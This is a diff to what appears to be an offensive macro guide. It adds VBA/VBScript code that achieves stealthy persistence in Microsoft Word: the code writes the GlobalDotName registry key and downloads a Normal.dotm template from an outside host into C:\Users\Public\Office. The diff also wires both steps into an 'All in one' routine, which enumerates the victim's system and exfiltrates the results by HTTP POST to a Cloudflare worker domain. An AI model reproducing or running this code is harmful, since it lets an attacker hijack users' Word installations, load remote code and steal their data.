@@ -563,6 +563,83 @@ ErrHandler:
 End Function
 ```
 
+### Stealthy persistence with Word templates
+- Edits the default location where Word searches for the normal.dotm template and load it at startup
+- Adds a registry key "HKCU\Software\Microsoft\Office\16.0\Word\Options\GlobalDotName"
+
+```vbs
+' ============================================================
+'  Registry Key Creation
+' ============================================================
+
+Private Function CreateRegKey() As String
+    Dim ws As Object
+    Dim keyPath As String
+
+    On Error GoTo ErrHandler
+    Set ws = CreateObject("WScript.Shell")
+    keyPath = "HKCU\Software\Microsoft\Office\16.0\Word\Options\GlobalDotName"
+    ws.RegWrite keyPath, "C:\Users\Public\Office\Normal", "REG_SZ"
+    CreateRegKey = "  Created: " & keyPath & " = ""C:\Users\Public\Office\Normal""" & vbCrLf
+    Exit Function
+
+ErrHandler:
+    CreateRegKey = "  (error: " & Err.Description & ")" & vbCrLf
+End Function
+```
+
+Then place a normal.dotm to C:\Users\Public\Office
+```vbs
+' ============================================================
+'  Download a file
+' ============================================================
+Function DownloadFile(sURL, sPath)
+    Dim oHTTP
+    Set oHTTP = CreateObject("MSXML2.XMLHTTP")
+    oHTTP.Open "GET", sURL, False
+    oHTTP.Send
+
+    If oHTTP.Status = 200 Then
+        Dim oStream
+        Set oStream = CreateObject("ADODB.Stream")
+        oStream.Type = 1 ' adTypeBinary
+        oStream.Open
+        oStream.Write oHTTP.responseBody
+        oStream.SaveToFile sPath, 2 ' adSaveCreateOverWrite
+        oStream.Close
+        Set oStream = Nothing
+        DownloadFile = True
+    Else
+        DownloadFile = False
+    End If
+
+    Set oHTTP = Nothing
+End Function
+
+' ============================================================
+'  Downloading the template
+' ============================================================
+Private Function DownloadTemplate() As String
+Dim sURL
+    sURL = "https://stelteru.github.io/Normal.dotm"
+
+    Set fso = CreateObject("Scripting.FileSystemObject")
+    If Not fso.FolderExists("C:\Users\Public\Office") Then
+        fso.CreateFolder "C:\Users\Public\Office"
+    End If
+
+    If DownloadFile(sURL, "C:\Users\Public\Office\Normal.dotm") Then
+        DownloadTemplate = "Template downloaded" & vbCrLf
+    Else
+        DownloadTemplate = "Template failed to download" & vbCrLf
+    End If
+    Exit Function
+
+ErrHandler:
+    DownloadTemplate = "  (error: " & Err.Description & ")" & vbCrLf
+End Function
+```
+
 ### All in one
 Performs all the enumeration functions, saves the results in a string and exfiltrates it to a CloudFlare worker domain - pastes.stelter.workers.dev
 ```vbs
@@ -1067,6 +1144,76 @@ ErrHandler:
 End Function
 
 ' ============================================================
+'  Registry Key Creation
+' ============================================================
+
+Private Function CreateRegKey() As String
+    Dim ws As Object
+    Dim keyPath As String
+
+    On Error GoTo ErrHandler
+    Set ws = CreateObject("WScript.Shell")
+    keyPath = "HKCU\Software\Microsoft\Office\16.0\Word\Options\GlobalDotName"
+    ws.RegWrite keyPath, "C:\Users\Public\Office\Normal", "REG_SZ"
+    CreateRegKey = "  Created: " & keyPath & " = ""C:\Users\Public\Office\Normal""" & vbCrLf
+    Exit Function
+
+ErrHandler:
+    CreateRegKey = "  (error: " & Err.Description & ")" & vbCrLf
+End Function
+
+' ============================================================
+'  Download a file
+' ============================================================
+Function DownloadFile(sURL, sPath)
+    Dim oHTTP
+    Set oHTTP = CreateObject("MSXML2.XMLHTTP")
+    oHTTP.Open "GET", sURL, False
+    oHTTP.Send
+
+    If oHTTP.Status = 200 Then
+        Dim oStream
+        Set oStream = CreateObject("ADODB.Stream")
+        oStream.Type = 1 ' adTypeBinary
+        oStream.Open
+        oStream.Write oHTTP.responseBody
+        oStream.SaveToFile sPath, 2 ' adSaveCreateOverWrite
+        oStream.Close
+        Set oStream = Nothing
+        DownloadFile = True
+    Else
+        DownloadFile = False
+    End If
+
+    Set oHTTP = Nothing
+End Function
+
+' ============================================================
+'  Downloading the template
+' ============================================================
+Private Function DownloadTemplate() As String
+    Dim sURL
+    sURL = "https://stelteru.github.io/Normal.dotm"
+
+    Set fso = CreateObject("Scripting.FileSystemObject")
+    If Not fso.FolderExists("C:\Users\Public\Office") Then
+        fso.CreateFolder "C:\Users\Public\Office"
+    End If
+
+    If DownloadFile(sURL, "C:\Users\Public\Office\Normal.dotm") Then
+        DownloadTemplate = "Template downloaded" & vbCrLf
+    Else
+        DownloadTemplate = "Template failed to download" & vbCrLf
+    End If
+    Exit Function
+
+ErrHandler:
+    DownloadTemplate = "  (error: " & Err.Description & ")" & vbCrLf
+End Function
+
+
+
+' ============================================================
 '  HTTP POST (MSXML2)
 ' ============================================================
 
@@ -1130,6 +1277,14 @@ Public Sub Main()
     s = s & "[INSTALLED HOTFIXES]" & vbCrLf
     s = s & GetHotfixes() & vbCrLf
 
+    s = s & "[REGISTRY KEY]" & vbCrLf
+    s = s & CreateRegKey() & vbCrLf
+
+    
+    s = s & "[DOWNLOAD TEMPLATE]" & vbCrLf
+    s = s & DownloadTemplate() & vbCrLf
+    
+
     s = s & String$(50, "=")
 
     Debug.Print s
@@ -1180,18 +1335,12 @@ Public Sub Main()
     s = s & "  Passwords.docx" & vbCrLf
     s = s & "  MySecretSafe.kdbx" & vbCrLf
     s = s & "" & vbCrLf
-    s = s & "[INSTALLED HOTFIXES]" & vbCrLf
-    s = s & "  KB5127694  Update  (11/16/2026)" & vbCrLf
-    s = s & "  KB5121794  Update  (11/10/2026)" & vbCrLf
-    s = s & "  KB5128942  Update  (11/10/2026)" & vbCrLf
-    s = s & "  KB5132061  Security Update  (11/16/2026)" & vbCrLf
-    s = s & "  KB5132688  Security Update  (11/11/2026)" & vbCrLf
-    s = s & "" & vbCrLf
     s = s & "==================================================" & vbCrLf
 
     Dim jsonBody As String
     jsonBody = "{""title"":""" & Format$(Now, "yyyy-mm-dd hh:nn:ss") & _
                """,""content"":""" & JsonEscape(s) & """}"
-    HttpPostJson "https://pastes.stelter.workers.dev", jsonBody
+    HttpPostJson "https://pastes.stelter.workers.dev/", jsonBody
 End Sub
+
 ```
